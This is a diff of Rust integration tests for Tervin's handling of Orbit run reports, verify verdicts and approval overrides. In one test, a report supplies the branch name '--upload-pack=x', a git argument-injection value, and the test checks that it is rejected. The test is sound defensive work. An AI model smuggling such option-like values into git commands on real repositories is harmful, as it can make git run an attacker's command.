+        .map(|m| (m.criterion_id.as_str(), m.status.as_str(), m.artifacts))
+        .collect();
+    assert_eq!(matched, [("c1", "PASS", 2), ("c2", "PASS", 0)]);
+    assert!(f
+        .host
+        .board
+        .criteria(&f.task)
+        .unwrap()
+        .iter()
+        .all(|c| c.met_at.is_none()));
+    assert!(
+        view.sub.contains(&format!("Orbit run {RUN}")),
+        "{}",
+        view.sub
+    );
+    assert!(
+        view.sub.contains("2 of 2 mandatory criteria PASS"),
+        "{}",
+        view.sub
+    );
+    assert!(view.sub.contains("by codex"), "{}", view.sub);
+    assert!(view.sub.contains("(as reported)"), "{}", view.sub);
+}
+
+#[tokio::test]
+async fn unmatched_report_criteria_are_counted_as_orbits_own() {
+    let Some(f) = Fixture::new() else { return };
+    f.a_run_that_blocks_then_succeeds();
+    f.launch().await;
+    f.answer("report", &fixture("report.json"), 0);
+    let view = orbit::report(&f.host, &f.task).await.unwrap();
+    assert_eq!(view.own, 1);
+}
+
+#[tokio::test]
+async fn a_report_branch_becomes_the_task_branch() {
+    let Some(f) = Fixture::new() else { return };
+    f.a_run_that_blocks_then_succeeds();
+    f.launch().await;
+    f.answer("report", &fixture("report.json"), 0);
+    orbit::report(&f.host, &f.task).await.unwrap();
+    let task = f.host.board.task(&f.task).unwrap().unwrap();
+    assert_eq!(task.branch.as_deref(), Some("orbit/cache-the-reader"));
+    // A branch name that would read as an option is not written.
+    f.answer(
+        "report",
+        &fixture("report.json").replace("orbit/cache-the-reader", "--upload-pack=x"),
+        0,
+    );
+    let _ = orbit::report(&f.host, &f.task).await;
+    let task = f.host.board.task(&f.task).unwrap().unwrap();
+    assert_eq!(task.branch.as_deref(), Some("orbit/cache-the-reader"));
+}
+
+#[tokio::test]
+async fn a_null_branch_leaves_the_task_branch_and_reads_base_dot_dot_candidate_in_a_real_repository(
+) {
+    let Some(f) = Fixture::new() else { return };
+    let base = git(f.root(), &["rev-parse", "HEAD"]);
+    std::fs::write(f.root().join("source"), "the candidate\n").unwrap();
+    git(f.root(), &["commit", "-q", "-am", "candidate"]);
+    let candidate = git(f.root(), &["rev-parse", "HEAD"]);
+    f.a_run_that_blocks_then_succeeds();
+    f.launch().await;
+    let before = f.host.board.task(&f.task).unwrap().unwrap().branch;
+    f.answer(
+        "report",
+        &fixture("report-null-branch.json")
+            .replace("BASE", &base)
+            .replace("CANDIDATE", &candidate),
+        0,
+    );
+    let view = orbit::report(&f.host, &f.task).await.unwrap();
+    assert_eq!(f.host.board.task(&f.task).unwrap().unwrap().branch, before);
+    assert_eq!(
+        view.range.as_deref(),
+        Some(format!("{base}..{candidate}").as_str())
+    );
+    assert!(view.sub.contains("no evidence record"), "{}", view.sub);
+    let files = tervin_app::commands::review_diff(
+        &git_service::GitService::new(),
+        f.root(),
+        git_service::DiffMode::Range {
+            base: base.clone(),
+            candidate: candidate.clone(),
+        },
+        None,
+    )
+    .unwrap();
+    assert_eq!(files.len(), 1);
+    assert_eq!(files[0].path, "source");
+}
+
+#[tokio::test]
+async fn report_exit_3_says_not_found_and_the_verdict_stays_usable() {
+    let Some(f) = Fixture::new() else { return };
+    f.a_run_that_blocks_then_succeeds();
+    f.launch().await;
+    f.answer(
+        "report",
+        "{\"error\":{\"code\":\"NOT_FOUND\",\"message\":\"no report\"}}\n",
+        3,
+    );
+    let view = orbit::report(&f.host, &f.task).await.unwrap();
+    assert!(
+        view.problem.as_deref().unwrap().contains("not found"),
+        "{:?}",
+        view.problem
+    );
+    assert!(view.matched.is_empty());
+}
+
+#[tokio::test]
+async fn verify_exit_14_draws_fail_on_its_tree_hash_with_its_reasons() {
+    let Some(f) = Fixture::new() else { return };
+    f.a_run_that_blocks_then_succeeds();
+    f.launch().await;
+    f.answer("verify", &fixture("verify-fail.json"), 14);
+    let view = orbit::verify(&f.host, &f.task).await.unwrap();
+    assert_eq!(view.verdict, orbit::VerifyVerdict::Fail);
+    assert_eq!(
+        view.sentence,
+        "Orbit verify: FAIL on 4b825dc642cb6eb9a060e54bf8d69288fbee4904, as reported by orbit"
+    );
+    assert_eq!(view.reasons, ["AC-1: check unit failed"]);
+    let call = f
+        .calls()
+        .into_iter()
+        .find(|c| c.args[0] == "verify")
+        .unwrap();
+    assert_eq!(
+        call.args,
+        [
+            "verify",
+            RUN,
+            "--repo",
+            &f.root().display().to_string(),
+            "--json"
+        ]
+    );
+}
+
+#[tokio::test]
+async fn verify_runs_only_on_a_press() {
+    let Some(f) = Fixture::new() else { return };
+    f.a_run_that_blocks_then_succeeds();
+    let run = f.launch().await;
+    f.answer("questions", "[]", 0);
+    f.answer("report", &fixture("report.json"), 0);
+    orbit::resume(&f.host, &f.task).await.unwrap();
+    orbit::settle(&f.host, &run);
+    let _ = orbit::report(&f.host, &f.task).await;
+    let _ = orbit::runs(&f.host);
+    assert!(!f.verbs().iter().any(|v| v == "verify"), "{:?}", f.verbs());
+}
+
+// The whole path, start to report: nothing in another terminal (SC-002).
+#[tokio::test]
+async fn a_goal_entered_in_tervin_runs_to_an_orbit_report_without_another_terminal() {
+    let Some(f) = Fixture::new() else { return };
+    f.a_run_that_blocks_then_succeeds();
+    let run = f.launch().await;
+    f.answer("questions", "[]", 0);
+    orbit::resume(&f.host, &f.task).await.unwrap();
+    orbit::settle(&f.host, &run);
+    f.answer("report", &fixture("report.json"), 0);
+    let view = orbit::report(&f.host, &f.task).await.unwrap();
+    assert_eq!(view.run_id, RUN);
+    assert_eq!(f.status(), TaskStatus::InReview);
+}
+
+// -------------------------------------------------- Approve against Orbit's verify (T032)
+
+#[tokio::test]
+async fn an_orbit_verify_fail_or_incomplete_refuses_approve_until_an_override_names_its_reason() {
+    let Some(f) = Fixture::new() else { return };
+    f.a_run_that_blocks_then_succeeds();
+    f.launch().await;
+    // Nothing verified yet: nothing to refuse on.
+    assert_eq!(orbit::approval(&f.host.dir, &f.task, None).unwrap(), None);
+    for (code, verdict) in [(14, "FAIL"), (15, "INCOMPLETE")] {
+        f.answer(
+            "verify",
+            &fixture("verify-fail.json").replace("\"FAIL\"", &format!("\"{verdict}\"")),
+            code,
+        );
+        orbit::verify(&f.host, &f.task).await.unwrap();
+        let refused = orbit::approval(&f.host.dir, &f.task, None).unwrap_err();
+        assert_eq!(refused.code, "orbit_verify_refuses");
+        assert!(refused.message.contains(verdict), "{}", refused.message);
+        assert!(
+            refused.message.contains("AC-1: check unit failed"),
+            "{}",
+            refused.message
+        );
+        // A blank reason is no reason.
+        assert!(orbit::approval(&f.host.dir, &f.task, Some("  ")).is_err());
+        let noted = orbit::approval(&f.host.dir, &f.task, Some("the check is flaky on CI only"))
+            .unwrap()
+            .unwrap();
+        assert!(noted.contains(verdict), "{noted}");
+        assert!(noted.contains("the check is flaky on CI only"), "{noted}");
+    }
+    // A later PASS lifts it.
+    f.answer(
+        "verify",
+        &fixture("verify-fail.json").replace("\"FAIL\"", "\"PASS\""),
+        0,
+    );
+    orbit::verify(&f.host, &f.task).await.unwrap();
+    assert_eq!(orbit::approval(&f.host.dir, &f.task, None).unwrap(), None);
+}
+
+#[tokio::test]
+async fn task_verdicts_three_endings_are_unchanged() {
+    // Send back and Reject read nothing of Orbit's; Approve is refused on a failed
+    // verify until a reason is given, and then ends as it always did.
+    for (verdict, ends, note) in [
+        (
+            Verdict::SendBack,
+            TaskStatus::ReadyForAgent,
+            Some("Try again"),
+        ),
+        (Verdict::Reject, TaskStatus::Cancelled, Some("Not this way")),
+        (Verdict::Approve, TaskStatus::Done, None),
+    ] {
+        let Some(f) = Fixture::new() else { return };
+        f.a_run_that_blocks_then_succeeds();
+        let run = f.launch().await;
+        f.answer("questions", "[]", 0);
+        orbit::resume(&f.host, &f.task).await.unwrap();
+        orbit::settle(&f.host, &run);
+        assert_eq!(f.status(), TaskStatus::InReview);
+        f.answer("verify", &fixture("verify-fail.json"), 14);
+        orbit::verify(&f.host, &f.task).await.unwrap();
+        let threads = parking_lot::RwLock::new(HashMap::new());
+        let worktrees = parking_lot::RwLock::new(HashMap::new());
+        let serial = tokio::sync::Mutex::new(());
+        let containers = tervin_app::containers::Reaper::new(
+            f.dir.path().join("records"),
+            f.host.board.clone(),
+            git_service::GitService::new(),
+        );
+        let host = || VerdictHost {
+            board: f.host.board.clone(),
+            git: git_service::GitService::new(),
+            root: f.host.root.clone(),
+            threads: &threads,
+            worktrees: &worktrees,
+            serial: &serial,
+            containers: &containers,
+            orbit: f.host.dir.clone(),
+        };
+        if verdict == Verdict::Approve {
+            let refused = work::decide_verdict(host(), &f.task, None, verdict, None, None, None)
+                .await
+                .unwrap_err();
+            assert_eq!(refused.code, "orbit_verify_refuses");
+            assert_eq!(f.status(), TaskStatus::InReview);
+        }
+        let reason = (verdict == Verdict::Approve).then_some("The check is flaky on CI only");
+        let task = work::decide_verdict(host(), &f.task, None, verdict, note, None, reason)
+            .await
+            .unwrap();
+        assert_eq!(task.status, ends);
+        let recorded = f.host.board.verdicts(&f.task).unwrap();
+        let body = recorded.last().unwrap().note.clone().unwrap_or_default();
+        assert_eq!(
+            body.contains("Override reason: The check is flaky on CI only"),
+            verdict == Verdict::Approve,
+            "{body}"
+        );
+    }
+}
